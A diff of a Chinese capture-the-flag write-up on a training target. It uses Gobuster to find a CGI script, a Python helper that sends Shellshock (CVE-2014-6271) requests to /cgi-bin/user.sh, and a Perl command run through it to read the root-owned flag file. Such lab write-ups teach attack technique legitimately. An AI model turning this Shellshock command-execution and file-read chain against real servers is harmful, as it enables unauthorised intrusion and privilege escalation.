@@ -27,7 +27,15 @@ $ curl -sS "http://$TARGET_IP/"
 
 ## 发现 CGI 脚本
 
-继续使用沙箱已有的 Web 资源字典进行目录和脚本枚举。当前站点包含 CGI 目录，但不允许直接列出其中的文件。发现目录后，应进一步调查实际资源，而不是把目录访问失败当作整个功能不存在。
+使用目录字典寻找 CGI 目录，再检查其中的脚本文件。以下以已安装 Gobuster 和 SecLists 的沙箱为例（字典路径按实际安装位置调整）：
+
+~~~bash
+$ WORDLIST=/usr/share/seclists/Discovery/Web-Content/common.txt
+$ gobuster dir -u "http://$TARGET_IP/" -w "$WORDLIST"
+$ gobuster dir -u "http://$TARGET_IP/cgi-bin/" -w "$WORDLIST" -x sh
+~~~
+
+目录本身可能返回 403 或 404，并不代表其中的脚本不可访问。若所选字典未收录目标文件名，需更换字典；上述枚举命令不是本轮实测记录。
 
 识别到 `user.sh` 后，访问该资源确认它的正常行为：
 
@@ -41,7 +49,7 @@ $ curl -i "http://$TARGET_IP/cgi-bin/user.sh"
 
 该训练环境使用 Apache CGI 调用未修补的 GNU Bash 4.3。Apache 会将 HTTP 请求相关字段传递给 CGI 进程；Shellshock（CVE-2014-6271）的根因是旧版 Bash 导入环境中的函数定义时没有正确限制解析边界。
 
-现有靶机验收测试已实现该环境的 HTTP 请求和身份检查。以下为仓库原有测试代码的相关部分，保留其行为，不另造一套利用方法。仅在当前平台分配的隔离实例中使用。
+为了观察 CGI 响应并逐步检查身份和授权，可以使用 Python 标准库发送 HTTP 请求。将下列代码保存为 `cgi_client.py`。仅对本题分配的隔离靶机使用。
 
 ~~~python
 import urllib.error
@@ -67,7 +75,14 @@ def shellshock(command):
     return request("/cgi-bin/user.sh", payload)
 ~~~
 
-在同一 Python 会话中，按照现有测试的身份检查步骤执行：
+启动交互式 Python 会话，输入本题靶机的完整 HTTP URL：
+
+~~~bash
+$ python3 -i cgi_client.py
+Target URL (assigned private lab instance): http://<靶机私网 IP>
+~~~
+
+在该会话中进行身份检查：
 
 ~~~pycon
 >>> status, identity = shellshock("/usr/bin/id")
@@ -77,7 +92,7 @@ def shellshock(command):
 uid=1001(shelly) ...
 ~~~
 
-上面只展示历史测试已经确认的 HTTP 状态与身份字段，省略随系统变化的其他输出。`shelly` 是目标 CGI 进程的 Linux 用户。此后的操作沿用同一 HTTP 执行上下文，不需要建立 SSH 或反向 Shell。
+上面仅展示响应中的关键身份字段，省略其余输出。`shelly` 是目标 CGI 进程的 Linux 用户。此后的操作沿用同一 HTTP 执行上下文，不需要建立 SSH 或反向 Shell。
 
 ## 检查 sudo 权限
 
@@ -99,7 +114,7 @@ uid=1001(shelly) ...
 
 ## 验证 Root Flag
 
-当前目标的 Root Flag 存放于 `/root/root.txt`，文件属于 root，权限为 `0600`。仓库现有网络验收测试通过 Perl 的文件读取功能验证这一权限边界；以下为原测试对应片段：
+当前目标的 Root Flag 存放于 `/root/root.txt`，文件属于 root，权限为 `0600`。这一阶段使用 Perl 的文件读取功能确认实际权限。在刚才的 Python 会话中输入以下代码：
 
 ~~~python
 root_command = (
@@ -109,7 +124,7 @@ root_command = (
 status, root_flag = shellshock(root_command)
 ~~~
 
-在同一 Python 会话中运行该片段后，查看返回结果：
+查看返回结果：
 
 ~~~pycon
 >>> print(status)
